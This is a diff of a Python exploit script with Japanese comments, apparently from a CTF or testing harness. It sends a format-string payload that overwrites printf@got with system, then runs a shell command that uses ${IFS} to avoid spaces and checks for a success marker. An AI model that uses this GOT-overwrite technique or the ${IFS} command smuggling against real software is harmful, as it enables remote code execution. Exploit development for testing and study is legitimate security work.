@@ -70,17 +70,11 @@ def run() -> bool:
         io.close()
         return False
 
-    io.sendline(payload)
-    time.sleep(0.4)
-    try:
-        # 出力形と入力形を分ける: shell は ${IFS} を空白に展開するので、
-        # 成功時の出力は「MARKER OK」、失敗時の echo は「echo${IFS}MARKER${IFS}OK」。
-        io.sendline(b"echo${IFS}" + MARKER + b"${IFS}OK")
-        time.sleep(0.5)
-        out = io.recvrepeat(1.0)
-    except EOFError:
-        out = b""
-    io.close()
+    # 1行目で printf@got を system に書き換え、2行目を system に渡して EOF で終了させる（T308）。
+    # 出力形と入力形を分ける: shell は ${IFS} を空白に展開するので、
+    # 成功時の出力は「MARKER OK」、失敗時の echo は「echo${IFS}MARKER${IFS}OK」。
+    cmd_line = b"echo${IFS}" + MARKER + b"${IFS}OK"
+    out, _rc = send_and_collect(io, payload + b"\n" + cmd_line, timeout=6, decode=False, block=False)
 
     # 失敗時は printf(buf) が "echo${IFS}PWNED_...${IFS}OK" をそのまま出す。
     # 展開後の形（マーカー + 空白 + OK）だけを成功とみなす。
